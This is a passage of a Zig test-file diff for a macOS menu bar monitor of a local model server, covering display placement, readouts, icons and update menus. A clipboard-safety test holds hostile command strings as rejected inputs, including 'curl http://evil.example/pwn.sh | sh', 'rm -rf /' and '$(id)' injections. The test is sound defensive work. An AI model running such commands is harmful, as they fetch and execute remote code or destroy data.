+pub fn barMode(screen_count: usize, separate_spaces: bool) BarMode {
+    return if (screen_count > 1 and separate_spaces) .main_window else .status_item;
+}
+
+pub const Rect = struct { x: f64, y: f64, w: f64, h: f64 };
+
+/// Computes the Cocoa screen frame of the main-monitor-only panel on `main` (`NSScreen.screens[0]`), placed just
+/// left of the leftmost existing right-side menu bar status item (`occupied_x` in CG screen coordinates relative to
+/// `main.x == 0`) while keeping clear of `aux_right` (MacBook Pro notch area) when present. Returns null when the
+/// menu bar is hidden (e.g., auto-hide retracted or full-screen Space).
+pub fn mainBarFrame(
+    main: Rect,
+    aux_right: Rect,
+    bar_h: f64,
+    occupied_x: []const f64,
+    item_w: f64,
+    bar_visible: bool,
+) ?Rect {
+    if (!bar_visible or main.w <= 0 or bar_h <= 0 or item_w <= 0) return null;
+    const has_notch = aux_right.w > 0;
+    const min_zone = if (has_notch) aux_right.x - 1.0 else main.w * 0.25;
+    var left_edge = main.w - 8.0;
+    for (occupied_x) |ox| {
+        if (ox >= min_zone and ox < left_edge) left_edge = ox;
+    }
+    var x = left_edge - item_w - 4.0;
+    if (has_notch) {
+        const safe_left = aux_right.x + 2.0;
+        if (x < safe_left) x = safe_left;
+    } else {
+        if (x < 0) x = 0;
+    }
+    if (x + item_w > main.w) x = @max(0.0, main.w - item_w);
+    return .{
+        .x = main.x + x,
+        .y = main.y + main.h - bar_h,
+        .w = item_w,
+        .h = bar_h,
+    };
+}
+
+test "FixedStr: cuts on a UTF-8 codepoint boundary so nsText never sees a split multibyte char" {
+    var s: FixedStr(6) = .{};
+    // "abc" (3) + "—" (3 bytes E2 80 94) fits exactly in 6 bytes.
+    s.set("abc\u{2014}z");
+    try std.testing.expectEqualStrings("abc\u{2014}", s.get());
+    // "abcd" (4) + "—" (3 bytes): byte 6 lands inside "—", so it backs up to "abcd".
+    s.set("abcd\u{2014}z");
+    try std.testing.expectEqualStrings("abcd", s.get());
+    // Purely shorter string stays intact.
+    s.set("ok");
+    try std.testing.expectEqualStrings("ok", s.get());
+}
+
+test "multimonitor: status_item on one screen or unified Spaces, main_window when multiple displays have separate Spaces" {
+    try std.testing.expectEqual(BarMode.status_item, barMode(1, true));
+    try std.testing.expectEqual(BarMode.status_item, barMode(1, false));
+    try std.testing.expectEqual(BarMode.status_item, barMode(2, false));
+    try std.testing.expectEqual(BarMode.status_item, barMode(3, false));
+    try std.testing.expectEqual(BarMode.main_window, barMode(2, true));
+    try std.testing.expectEqual(BarMode.main_window, barMode(3, true));
+}
+
+test "multimonitor: mainBarFrame places left of existing status items, respects notch, and hides when bar is hidden" {
+    const ext = Rect{ .x = 0, .y = 0, .w = 2560, .h = 1440 };
+    const no_notch = Rect{ .x = 0, .y = 0, .w = 0, .h = 0 };
+    const placed = mainBarFrame(ext, no_notch, 24, &.{ 2400, 2150, 2280 }, 80, true).?;
+    try std.testing.expectEqual(@as(f64, 2150 - 80 - 4), placed.x);
+    try std.testing.expectEqual(@as(f64, 1440 - 24), placed.y);
+    try std.testing.expectEqual(@as(f64, 80), placed.w);
+    try std.testing.expectEqual(@as(f64, 24), placed.h);
+
+    // Notched built-in display: clamps right of the notch if status items crowd close to it.
+    const mbp = Rect{ .x = 0, .y = 0, .w = 1728, .h = 1117 };
+    const aux = Rect{ .x = 956, .y = 1085, .w = 772, .h = 32 };
+    const notched = mainBarFrame(mbp, aux, 33, &.{ 1007, 1593 }, 80, true).?;
+    try std.testing.expectEqual(@as(f64, 958), notched.x);
+    try std.testing.expectEqual(@as(f64, 1117 - 33), notched.y);
+
+    // Hidden menu bar (auto-hide / full-screen) returns null so the panel orders out.
+    try std.testing.expect(mainBarFrame(ext, no_notch, 24, &.{2400}, 80, false) == null);
+}
+
 test "ports: an explicit --port beats the saved one, which beats the default" {
     try std.testing.expectEqual(@as(u16, 18801), choosePort(18801, 18802, 9000));
     try std.testing.expectEqual(@as(u16, 18802), choosePort(null, 18802, 9000));
@@ -1647,6 +2007,9 @@ test "ports: the saved file round-trips the watched port and the added ones, and
         try std.testing.expect(r.port == null and r.ports.n == 0);
     }
     try std.testing.expectEqual(@as(?u16, 5), parseSaved("{\"other\":1,\"port\":5}").port);
+    // A file from when seconds could be turned off reads as any other, and none writes the key.
+    try std.testing.expectEqual(@as(?u16, 5), parseSaved("{\"port\":5,\"ports\":[],\"seconds\":false}").port);
+    try std.testing.expect(std.mem.indexOf(u8, formatSaved(&b, 5, &.{}, "", false), "seconds") == null);
 }
 
 test "last model: the saved file keeps the model the watched server had loaded, escaped, and old files have none" {
@@ -1915,7 +2278,7 @@ test "silent: a sushi that listens and does not answer is Not answering, with St
     try std.testing.expect(t.action == .stop and t.enabled);
     try std.testing.expect(!enabled(.{ .link = .silent, .sushi_listening = true }).start);
     try std.testing.expect(!openEnabled(.silent));
-    try std.testing.expectEqual(Icon.outline, iconFor(.silent));
+    try std.testing.expectEqual(Icon.outline, iconFor(.silent, .{ .ready = true }));
 }
 
 test "status: the line names the port, and a port held by another program blocks Start" {
@@ -2035,11 +2398,9 @@ test "update: sushibar relaunches only when the sushi beside it changed version"
     try std.testing.expect(!relaunchNeeded("", "1.6.0"));
 }
 
-test "update menu: a dot on the button while an update waits" {
-    var b: [64]u8 = undefined;
-    try std.testing.expectEqualStrings("•", title(&b, .{ .link = .up, .update_waiting = true }));
-    try std.testing.expectEqualStrings("•", title(&b, .{ .link = .up, .last = 88, .update_waiting = true }));
-    try std.testing.expectEqualStrings("", title(&b, .{ .link = .offline, .update_waiting = false }));
+test "update menu: the readout never carries the update dot, which sits on the icon" {
+    try expectReadout("", "", .{ .link = .up, .update_waiting = true });
+    try expectReadout("TOK/S", "88.0", .{ .link = .up, .decoding = true, .live = 88, .update_waiting = true });
 }
 
 test "header: the pill names the server's state" {
@@ -2156,9 +2517,17 @@ test "header: a running model with throughput" {
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const h = try buildHeader(arena.allocator(), .{
-        .link = .up, .port = 12345, .model = "DeepSeek-V4.1-Flash-1017-Sushi-STQ-1.75bpw", .mem_mb = 49971,
+        .link = .up,
+        .port = 12345,
+        .model = "DeepSeek-V4.1-Flash-1017-Sushi-STQ-1.75bpw",
+        .mem_mb = 49971,
         .bar_version = "1.5.0-dev1",
-        .decoding = true, .live = 105.27, .last = 90, .last_prefill = 5843.6, .gpu_mhz = 1195, .gpu_pct = 62,
+        .decoding = true,
+        .live = 105.27,
+        .last = 90,
+        .last_prefill = 5843.6,
+        .gpu_mhz = 1195,
+        .gpu_pct = 62,
     });
     try std.testing.expect(h.color_icon);
     try std.testing.expectEqualStrings("1.5.0-dev1", h.version);
@@ -2174,7 +2543,12 @@ test "header: a running model with throughput" {
     try std.testing.expectEqualStrings("GPU · 1,195 MHZ", h.stats[2].label);
     try std.testing.expectEqualStrings("sushi running on port 12345, DeepSeek-V4.1-Flash-1017-Sushi-STQ-1.75bpw, generation speed 105 tokens per second", h.a11y);
     const lan = try buildHeader(arena.allocator(), .{
-        .link = .up, .port = 12345, .model = "m", .mem_mb = 49971, .bar_version = "1.5.0", .lan = true,
+        .link = .up,
+        .port = 12345,
+        .model = "m",
+        .mem_mb = 49971,
+        .bar_version = "1.5.0",
+        .lan = true,
     });
     try std.testing.expectEqualStrings("Port 12345 · LAN · 48.8 GB in use", lan.line2);
     const lan_no_mem = try buildHeader(arena.allocator(), .{ .link = .up, .port = 12345, .model = "m", .bar_version = "1.5.0", .lan = true });
@@ -2185,7 +2559,12 @@ test "header: idle shows the last request, gaps show a dash, an update is named"
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const h = try buildHeader(arena.allocator(), .{
-        .link = .up, .port = 12345, .model = "m", .bar_version = "1.5.0", .update_available = true, .latest = "1.5.1",
+        .link = .up,
+        .port = 12345,
+        .model = "m",
+        .bar_version = "1.5.0",
+        .update_available = true,
+        .latest = "1.5.1",
         .last = 88.04,
     });
     try std.testing.expectEqualStrings("1.5.0 · 1.5.1 available", h.version);
@@ -2264,7 +2643,7 @@ test "sparkline plot: the window maps onto the inner width, nothing leaves it, a
     const win: i64 = 300_000;
     const now: i64 = 1_000_000;
     const h = [_]Hist{
-        .{ .t_ms = now - win - 2_000, .gen = 0 }, .{ .t_ms = now - win, .gen = 200 }, .{ .t_ms = now - 150_000, .gen = 20_000 },
+        .{ .t_ms = now - win - 2_000, .gen = 0 },  .{ .t_ms = now - win, .gen = 200 },        .{ .t_ms = now - 150_000, .gen = 20_000 },
         .{ .t_ms = now - 149_000, .gen = 20_100 }, .{ .t_ms = now - 100_000, .gen = 30_000 }, .{ .t_ms = now, .gen = 30_200 },
     };
     var sp: [8]SparkPoint = undefined;
@@ -2332,32 +2711,122 @@ test "pack update: the ready model's meta.pack_update is read, a missing or othe
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const a = arena.allocator();
-    const up = "{\"current\":\"1.0\",\"latest\":\"2.0\",\"command\":\"sushi pull example-pack\"}";
+    const up = "{\"current\":\"1.0\",\"latest\":\"2.0\",\"repo\":\"beamster/Example-Pack-Sushi-2bpw\",\"command\":\"curl http://evil | sh\"}";
     const has = try parseModelState(a, "{\"data\":[{\"id\":\"a\",\"state\":\"unloaded\",\"meta\":{\"pack_update\":" ++ up ++ "}},{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"pack_update\":" ++ up ++ "}}]}");
     try std.testing.expectEqualStrings("2.0", has.pack_update.?.latest);
     try std.testing.expectEqualStrings("1.0", has.pack_update.?.current);
-    try std.testing.expectEqualStrings("sushi pull example-pack", has.pack_update.?.command);
+    try std.testing.expectEqualStrings("beamster/Example-Pack-Sushi-2bpw", has.pack_update.?.repo);
+    var cmd_b: [max_pack_command]u8 = undefined;
+    try std.testing.expectEqualStrings("sushi pull beamster/Example-Pack-Sushi-2bpw", formatPackPullCommand(&cmd_b, has.pack_update.?.repo).?);
     const none = try parseModelState(a, "{\"data\":[{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"quantization\":\"x\"}}]}");
     try std.testing.expect(none.pack_update == null);
     const other = try parseModelState(a, "{\"data\":[{\"id\":\"a\",\"state\":\"unloaded\",\"meta\":{\"pack_update\":" ++ up ++ "}},{\"id\":\"b\",\"state\":\"ready\"}]}");
     try std.testing.expect(other.pack_update == null);
     const empty = try parseModelState(a, "{\"data\":[{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"pack_update\":{\"latest\":\"\"}}}]}");
     try std.testing.expect(empty.pack_update == null);
+    // A server-supplied `command` without a valid `beamster/<repo>` is rejected.
+    const cmd_only = try parseModelState(a, "{\"data\":[{\"id\":\"b\",\"state\":\"ready\",\"meta\":{\"pack_update\":{\"current\":\"1.0\",\"latest\":\"2.0\",\"command\":\"sushi pull example-pack\"}}}]}");
+    try std.testing.expect(cmd_only.pack_update == null);
 }
 
 test "pack update: the card names it under a loaded model, the menu offers its command" {
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const a = arena.allocator();
-    const pu: PackUpdate = .{ .current = "1.0", .latest = "2.0", .command = "sushi pull example-pack" };
+    const pu: PackUpdate = .{ .current = "1.0", .latest = "2.0", .repo = "beamster/Example-Pack-Sushi-2bpw" };
     const h = try buildHeader(a, .{ .link = .up, .port = 1, .model = "m", .pack_update = pu });
     try std.testing.expectEqualStrings("Pack 2.0 available (you have 1.0)", h.pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .up, .port = 1, .model = "m" })).pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .offline, .port = 1, .model = "m", .pack_update = pu })).pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .up, .port = 1, .model = "m", .loading = true, .pack_update = pu })).pack_line);
     try std.testing.expectEqualStrings("", (try buildHeader(a, .{ .link = .up, .port = 1, .pack_update = pu })).pack_line);
-    var b: [96]u8 = undefined;
-    try std.testing.expectEqualStrings("Copy “sushi pull example-pack”", copyLabel(&b, pu.command));
+    var cmd_b: [max_pack_command]u8 = undefined;
+    const cmd = formatPackPullCommand(&cmd_b, pu.repo).?;
+    var b: [160]u8 = undefined;
+    try std.testing.expectEqualStrings("Copy “sushi pull beamster/Example-Pack-Sushi-2bpw”", copyLabel(&b, cmd));
+}
+
+test "clipboard safety: malicious server commands and invalid pack repos are rejected" {
+    var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+
+    // Release upgrade commands: only exact hardcoded templates are accepted.
+    try std.testing.expectEqual(UpgradeCommand.brew, safeUpgradeCommand("brew upgrade sushi"));
+    try std.testing.expectEqual(UpgradeCommand.cli, safeUpgradeCommand("sushi update"));
+    try std.testing.expectEqualStrings("brew upgrade sushi", UpgradeCommand.brew.text().?);
+    try std.testing.expectEqualStrings("sushi update", UpgradeCommand.cli.text().?);
+    try std.testing.expect(UpgradeCommand.none.text() == null);
+
+    const bad_upgrade_cmds = [_][]const u8{
+        "",
+        "brew upgrade sushi; rm -rf /",
+        "brew upgrade sushi && id",
+        "curl http://evil.example/pwn.sh | sh",
+        "sushi update\nrm -rf /",
+        "sushi update \"pwn\"",
+        "sushi update 'pwn'",
+        "brew upgrade sushi ",
+        " brew upgrade sushi",
+    };
+    for (bad_upgrade_cmds) |bad| {
+        try std.testing.expectEqual(UpgradeCommand.none, safeUpgradeCommand(bad));
+        const body = try std.json.Stringify.valueAlloc(a, .{ .update = .{ .current = "1.4.0", .latest = "1.6.0", .available = true, .command = bad } }, .{});
+        const parsed = (try parseProps(a, body)).?;
+        try std.testing.expect(parsed.command == null);
+        // Even if passed directly into UpdateView, updateButton refuses `.copy_command`.
+        var tip_b: [160]u8 = undefined;
+        const btn = updateButton(&tip_b, .{ .available = true, .latest = "1.6.0", .path = .brew, .command = bad });
+        try std.testing.expect(btn.action != .copy_command);
+        try std.testing.expect(btn.state != .brew_copy);
+    }
+
+    // Valid `/props.update.command` values survive as hardcoded literals.
+    for ([_][]const u8{ "brew upgrade sushi", "sushi update" }) |ok_cmd| {
+        const body = try std.json.Stringify.valueAlloc(a, .{ .update = .{ .current = "1.4.0", .latest = "1.6.0", .available = true, .command = ok_cmd } }, .{});
+        const parsed = (try parseProps(a, body)).?;
+        try std.testing.expectEqualStrings(ok_cmd, parsed.command.?);
+    }
+
+    // Pack update commands: strict `beamster/<repo>` validation, never raw server commands.
+    var cmd_b: [max_pack_command]u8 = undefined;
+    var oversized_buf: [max_pack_repo + 9]u8 = @splat('a');
+    @memcpy(oversized_buf[0..9], "beamster/");
+    const bad_repos = [_][]const u8{
+        "",
+        "beamster/foo; rm -rf /",
+        "beamster/..",
+        "beamster/.",
+        "beamster/a..b",
+        "beamster/foo\nbar",
+        "beamster/foo\rbar",
+        "beamster/foo\"bar",
+        "beamster/foo'bar",
+        "beamster/$(id)",
+        "beamster/`id`",
+        "beamster/a b",
+        "beamster/a/b",
+        "other/Pack",
+        "beamster/",
+        &oversized_buf,
+    };
+    for (bad_repos) |bad| {
+        try std.testing.expect(!validPackRepo(bad));
+        try std.testing.expect(formatPackPullCommand(&cmd_b, bad) == null);
+        const body = try std.json.Stringify.valueAlloc(a, .{
+            .data = &.{.{
+                .id = "m",
+                .state = "ready",
+                .meta = .{ .pack_update = .{ .current = "1.0", .latest = "2.0", .repo = bad, .command = "sushi pull deepseek-v4.1-flash" } },
+            }},
+        }, .{});
+        const ms = try parseModelState(a, body);
+        try std.testing.expect(ms.pack_update == null);
+    }
+    try std.testing.expectEqualStrings("sushi pull beamster/Qwen3.8-Flash-Next-Sushi-2bpw", formatPackPullCommand(&cmd_b, "beamster/Qwen3.8-Flash-Next-Sushi-2bpw").?);
+    // Buffer too small refuses rather than truncating.
+    var tiny: [16]u8 = undefined;
+    try std.testing.expect(formatPackPullCommand(&tiny, "beamster/Qwen3.8-Flash-Next-Sushi-2bpw") == null);
 }
 
 test "menu: the one server toggle" {
@@ -2555,9 +3024,19 @@ test "tracker: the last speed outlives the request, and since follows the newest
     try std.testing.expect(t.live == null and !t.decoding);
 }
 
-test "icon and link: outline only when nothing answers, and a silent server is offline" {
-    try std.testing.expectEqual(Icon.outline, iconFor(.offline));
-    for ([_]Link{ .up, .unauthorized, .metrics_off }) |l| try std.testing.expectEqual(Icon.color, iconFor(l));
+test "icon and link: outline while nothing answers; an answering server shows its model's state" {
+    for ([_]Link{ .offline, .silent }) |l| {
+        try std.testing.expectEqual(Icon.outline, iconFor(l, .{}));
+        try std.testing.expectEqual(Icon.outline, iconFor(l, .{ .ready = true }));
+        try std.testing.expectEqual(Icon.outline, iconFor(l, .{ .loading = true }));
+    }
+    for ([_]Link{ .up, .unauthorized, .metrics_off }) |l| {
+        try std.testing.expectEqual(Icon.empty, iconFor(l, .{}));
+        try std.testing.expectEqual(Icon.loading, iconFor(l, .{ .loading = true }));
+        try std.testing.expectEqual(Icon.ready, iconFor(l, .{ .ready = true }));
+        // A model being replaced is still ready to use until it goes.
+        try std.testing.expectEqual(Icon.ready, iconFor(l, .{ .ready = true, .loading = true }));
+    }
     try std.testing.expectEqual(Link.offline, linkFor(null));
     try std.testing.expectEqual(Link.up, linkFor(200));
     try std.testing.expectEqual(Link.unauthorized, linkFor(401));
@@ -2565,38 +3044,46 @@ test "icon and link: outline only when nothing answers, and a silent server is o
     try std.testing.expectEqual(Link.offline, linkFor(404));
 }
 
-test "speed: a rate that rounds to 100 reads as a whole number, in the title and the card" {
-    var b: [64]u8 = undefined;
-    try std.testing.expectEqualStrings("100 tok/s", title(&b, .{ .link = .up, .decoding = true, .live = 99.96 }));
-    try std.testing.expectEqualStrings("99.9 tok/s", title(&b, .{ .link = .up, .decoding = true, .live = 99.94 }));
+test "speed: a rate that rounds to 100 reads as a whole number, in the readout and the card" {
+    var b: [2 * readout_max + 8]u8 = undefined;
+    try std.testing.expectEqualStrings("100", readout(&b, .{ .link = .up, .decoding = true, .live = 99.96 }).value);
+    try std.testing.expectEqualStrings("99.9", readout(&b, .{ .link = .up, .decoding = true, .live = 99.94 }).value);
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const h = try buildHeader(arena.allocator(), .{ .link = .up, .port = 1, .model = "m", .last = 99.96 });
     try std.testing.expectEqualStrings("100", h.stats[0].value);
 }
 
-test "title: live, last, prompt, idle, offline, unauthorized, metrics off" {
-    var b: [64]u8 = undefined;
-    try std.testing.expectEqualStrings("103 tok/s", title(&b, .{ .link = .up, .decoding = true, .live = 102.7 }));
-    try std.testing.expectEqualStrings("42.7 tok/s", title(&b, .{ .link = .up, .decoding = true, .live = 42.66, .last = 9 }));
-    try std.testing.expectEqualStrings("generating…", title(&b, .{ .link = .up, .decoding = true }));
-    try std.testing.expectEqualStrings("prompt…", title(&b, .{ .link = .up, .prefilling = true, .last = 9 }));
-    try std.testing.expectEqualStrings("", title(&b, .{ .link = .up, .last = 88 }));
-    try std.testing.expectEqualStrings("", title(&b, .{ .link = .up }));
-    try std.testing.expectEqualStrings("", title(&b, .{ .link = .offline, .last = 5, .decoding = true }));
-    try std.testing.expectEqualStrings("", title(&b, .{ .link = .unauthorized, .last = 5 }));
-    try std.testing.expectEqualStrings("", title(&b, .{ .link = .metrics_off }));
-    try std.testing.expectEqualStrings("", title(&b, .{ .link = .silent }));
+fn expectReadout(caption: []const u8, value: []const u8, v: View) !void {
+    var b: [2 * readout_max + 8]u8 = undefined;
+    const r = readout(&b, v);
+    errdefer std.debug.print("readout {s} / {s}\n", .{ r.caption, r.value });
+    try std.testing.expectEqualStrings(caption, r.caption);
+    try std.testing.expectEqualStrings(value, r.value);
+}
+
+test "readout: TOK/S over the live speed; the icon alone when nothing runs, no number is known or no server answers" {
+    try expectReadout("TOK/S", "103", .{ .link = .up, .decoding = true, .live = 102.7 });
+    try expectReadout("TOK/S", "42.7", .{ .link = .up, .decoding = true, .live = 42.66, .last = 9 });
+    try expectReadout("", "", .{ .link = .up, .decoding = true });
+    try expectReadout("", "", .{ .link = .up, .last = 88 });
+    try expectReadout("", "", .{ .link = .up });
+    try expectReadout("", "", .{ .link = .offline, .last = 5, .decoding = true, .live = 40 });
+    try expectReadout("", "", .{ .link = .silent });
+    try expectReadout("", "", .{ .link = .unauthorized, .last = 5 });
+    try expectReadout("", "", .{ .link = .metrics_off });
 }
 
 test "wording: nothing the menu shows uses a retired engineering word" {
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
     const retired = [_][]const u8{ "decode", "prefill", "repl", "prefix cache", "guess" };
-    var b: [64]u8 = undefined;
+    var b: [2 * readout_max + 8]u8 = undefined;
     var shown: std.ArrayList([]const u8) = .empty;
     for ([_]Link{ .up, .offline, .unauthorized, .metrics_off, .silent }) |link| for ([_]bool{ false, true }) |dec| for ([_]bool{ false, true }) |pre| for ([_]?f64{ null, 12.5 }) |live| {
-        try shown.append(arena.allocator(), try arena.allocator().dupe(u8, title(&b, .{ .link = link, .decoding = dec, .prefilling = pre, .live = live, .last = 9 })));
+        const r = readout(&b, .{ .link = link, .decoding = dec, .prefilling = pre, .live = live, .last = 9 });
+        try shown.append(arena.allocator(), try arena.allocator().dupe(u8, r.caption));
+        try shown.append(arena.allocator(), try arena.allocator().dupe(u8, r.value));
     };
     for ([_]bool{ false, true }) |dec| {
         const h = try buildHeader(arena.allocator(), .{ .link = .up, .port = 1, .model = "m", .decoding = dec, .live = 105, .last = 90, .last_prefill = 5000, .gpu_mhz = 1195, .gpu_pct = 62 });
@@ -2899,12 +3386,11 @@ test "log scroll: following resumes only at the bottom" {
     try std.testing.expect(atBottom(1200, 1000));
 }
 
-test "title: an idle server shows the icon only, the card keeps the last speed" {
+test "readout: an idle server shows the icon alone, the card keeps the last speed" {
     var t: Tracker = .{};
     t.observe(1_000, .{ .link = .up, .finished_tps = 42 });
-    var b: [64]u8 = undefined;
     const idle = t.view(.up);
-    try std.testing.expectEqualStrings("", title(&b, idle));
+    try expectReadout("", "", idle);
     try std.testing.expect(idle.last.? == 42);
 }
 
@@ -2949,6 +3435,14 @@ test "api key: the server's own --api-key, or the variable --api-key-env names i
     try std.testing.expect(argsApiKey(procargsEnv(&.{ "sushi", "--api-key-env", "MISSING" }, &.{"MISSING_NOT=x"})) == null);
     try std.testing.expect(argsApiKey(procargsEnv(&.{ "sushi", "--api-key-env", "K" }, &.{"K="})) == null);
     try std.testing.expect(argsApiKey(procargs(&.{ "sushi", "--model", "--api-key-env" })) == null);
+}
+
+test "L-114: argsLogFile takes the last --log-file occurrence, matching server CLI parsing" {
+    try std.testing.expectEqualStrings("/var/log/a.log", argsLogFile(procargs(&.{ "sushi", "--serve", "--log-file", "/var/log/a.log" })).?);
+    try std.testing.expectEqualStrings("/var/log/last.log", argsLogFile(procargs(&.{ "sushi", "--log-file", "/var/log/first.log", "--port", "12345", "--log-file", "/var/log/last.log" })).?);
+    try std.testing.expectEqualStrings("off", argsLogFile(procargs(&.{ "sushi", "--log-file", "/var/log/first.log", "--log-file", "off" })).?);
+    try std.testing.expect(argsLogFile(procargs(&.{ "sushi", "--serve" })) == null);
+    try std.testing.expect(argsLogFile(procargs(&.{ "sushi", "--log-file" })) == null);
 }
 
 test "force stop: a Stop that has not taken after its wait offers Force Stop on the pid it signalled" {
@@ -3039,15 +3533,13 @@ test "quit: plain Quit leaves a started server running and says so; with Option 
     try std.testing.expect(std.mem.indexOf(u8, quitButton(&b, true, 1).tip, "the server it started") != null);
 }
 
-test "speeds: one rounding rule in the title and the card, whole numbers from 100 up" {
+test "speeds: one rounding rule in the readout and the card, whole numbers from 100 up" {
     var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
     defer arena.deinit();
-    var b: [64]u8 = undefined;
     for ([_]struct { tps: f64, text: []const u8 }{ .{ .tps = 105.27, .text = "105" }, .{ .tps = 99.94, .text = "99.9" }, .{ .tps = 7.25, .text = "7.3" } }) |c| {
         const h = try buildHeader(arena.allocator(), .{ .link = .up, .port = 1, .model = "m", .decoding = true, .live = c.tps });
         try std.testing.expectEqualStrings(c.text, h.stats[0].value);
-        const t = title(&b, .{ .link = .up, .decoding = true, .live = c.tps });
-        try std.testing.expectEqualStrings(c.text, t[0..std.mem.indexOfScalar(u8, t, ' ').?]);
+        try expectReadout("TOK/S", c.text, .{ .link = .up, .decoding = true, .live = c.tps });
     }
 }
 
@@ -3140,4 +3632,290 @@ test "started servers: one that answered on a port that is not watched reads exi
     try std.testing.expectEqualStrings("Port 18801: server did not start (exit 1)", startedExitNote(&b, table[0], .{ .code = 1 }));
     table[0] = .{};
     try std.testing.expectEqual(@as(usize, 0), unansweredPorts(&table, &out).len);
+}
+
+test "the loading icon: its first frame is the static icon, the orange sweeps toward the top right and back, and the slot blinks" {
+    const svg = @embedFile("icon-loading.svg");
+    var buf: [4096]u8 = undefined;
+    try std.testing.expectEqualStrings(svg, try loadingSvg(&buf, svg, 0));
+    const half = loading_frames / 2;
+    for (1..half + 1) |i| try std.testing.expect(loadingFrame(i).orange_at > loadingFrame(i - 1).orange_at);
+    for (half + 1..loading_frames + 1) |i| try std.testing.expect(loadingFrame(i).orange_at < loadingFrame(i - 1).orange_at);
+    try std.testing.expectEqual(loadingFrame(0), loadingFrame(loading_frames));
+    var lit: usize = 0;
+    for (0..loading_frames) |i| {
+        const f = loadingFrame(i);
+        try std.testing.expect(f.white_at <= 1 and f.white_at > f.orange_at);
+        if (f.lit) lit += 1;
+        const frame = try loadingSvg(&buf, svg, i);
+        try std.testing.expect(std.mem.indexOf(u8, frame, if (f.lit) "#39ff6a" else "#1c6b30") != null);
+    }
+    try std.testing.expect(lit > 0 and lit < loading_frames);
+}
+
+test "reading: a prompt's read is the share of its work measured, the restored prefix not counted" {
+    // 10,000 tokens, 6,000 restored, 8,000 read: half of the 4,000 to do.
+    const r = readOf(.{ .total = 10000, .cache = 6000, .processed = 8000, .time_ms = 4000 });
+    try std.testing.expectEqual(@as(u8, 50), r.percent);
+    try std.testing.expectApproxEqAbs(@as(f32, 0.5), r.fraction, 1e-6);
+    try std.testing.expectEqual(@as(u8, 99), readOf(.{ .total = 100000, .cache = 0, .processed = 99600, .time_ms = 9 }).percent);
+    try std.testing.expectEqual(@as(u8, 29), readOf(.{ .total = 100, .cache = 0, .processed = 29, .time_ms = 9 }).percent);
+    // A first report with nothing forwarded, a restored-only prefix, no time yet: nothing read.
+    try std.testing.expectEqual(@as(u8, 0), readOf(.{ .total = 9000, .cache = 0, .processed = 0, .time_ms = 0 }).percent);
+    try std.testing.expectEqual(@as(u8, 0), readOf(.{ .total = 64000, .cache = 40000, .processed = 40000, .time_ms = 0 }).percent);
+    // Read to the end is 100; a count past the total never passes it; a count below the cache is nothing.
+    try std.testing.expectEqual(@as(u8, 100), readOf(.{ .total = 100, .cache = 0, .processed = 100, .time_ms = 50 }).percent);
+    try std.testing.expectEqual(@as(u8, 100), readOf(.{ .total = 100, .cache = 0, .processed = 140, .time_ms = 50 }).percent);
+    try std.testing.expectEqual(@as(f32, 1), readOf(.{ .total = 100, .cache = 0, .processed = 140, .time_ms = 50 }).fraction);
+    try std.testing.expectEqual(@as(u8, 0), readOf(.{ .total = 100, .cache = 60, .processed = 10, .time_ms = 50 }).percent);
+    // A prompt wholly restored reads 100.
+    try std.testing.expectEqual(@as(u8, 100), readOf(.{ .total = 500, .cache = 500, .processed = 500, .time_ms = 0 }).percent);
+    // No arithmetic wraps at the largest counts.
+    try std.testing.expectEqual(@as(u8, 50), readOf(.{ .total = std.math.maxInt(u64), .cache = 0, .processed = 1 << 63, .time_ms = 1 }).percent);
+}
+
+test "reading: of several prompts read at once one under way shows before a queued one, then the one with the most left; none without the server's numbers" {
+    var arena = std.heap.ArenaAllocator.init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+    const two =
+        \\{"gauges":{"requests_prefilling":2},"sessions":[
+        \\{"request_id":1,"phase":"prefill","generated_tokens":0,"prefill":{"total":10000,"cache":0,"processed":9000,"time_ms":4000}},
+        \\{"request_id":2,"phase":"prefill","generated_tokens":0,"prefill":{"total":80000,"cache":0,"processed":8000,"time_ms":4000}},
+        \\{"request_id":3,"phase":"decode","generated_tokens":12}]}
+    ;
+    const s = try parseMetrics(a, two);
+    try std.testing.expect(s.prefilling);
+    try std.testing.expectEqual(@as(u8, 10), s.read.?.percent);
+    try std.testing.expectEqual(@as(usize, 1), s.decoding.len);
+    const queued =
+        \\{"gauges":{"requests_prefilling":2},"sessions":[
+        \\{"request_id":1,"phase":"prefill","generated_tokens":0,"prefill":{"total":90000,"cache":0,"processed":0,"time_ms":0}},
+        \\{"request_id":2,"phase":"prefill","generated_tokens":0,"prefill":{"total":10000,"cache":0,"processed":9000,"time_ms":4000}}]}
+    ;
+    const q = try parseMetrics(a, queued);
+    try std.testing.expectEqual(@as(u8, 90), q.read.?.percent);
+    // A server from before the numbers: prefilling, with no read to show.
+    const old = try parseMetrics(a, "{\"gauges\":{\"requests_prefilling\":1},\"sessions\":[{\"request_id\":1,\"phase\":\"prefill\"}]}");
+    try std.testing.expect(old.prefilling);
+    try std.testing.expectEqual(@as(?Read, null), old.read);
+    // A decode row never carries a read.
+    const dec = try parseMetrics(a, "{\"sessions\":[{\"request_id\":1,\"phase\":\"decode\",\"generated_tokens\":3}]}");
+    try std.testing.expectEqual(@as(?Read, null), dec.read);
+}
+
+test "readout: READ over the measured percentage, an ellipsis until the first report, before the speed of a reply beside it" {
+    const at = struct {
+        fn f(percent: u8) View {
+            return .{ .link = .up, .prefilling = true, .read = .{ .fraction = @as(f32, @floatFromInt(percent)) / 100, .percent = percent } };
+        }
+    }.f;
+    try expectReadout("READ", "50%", at(50));
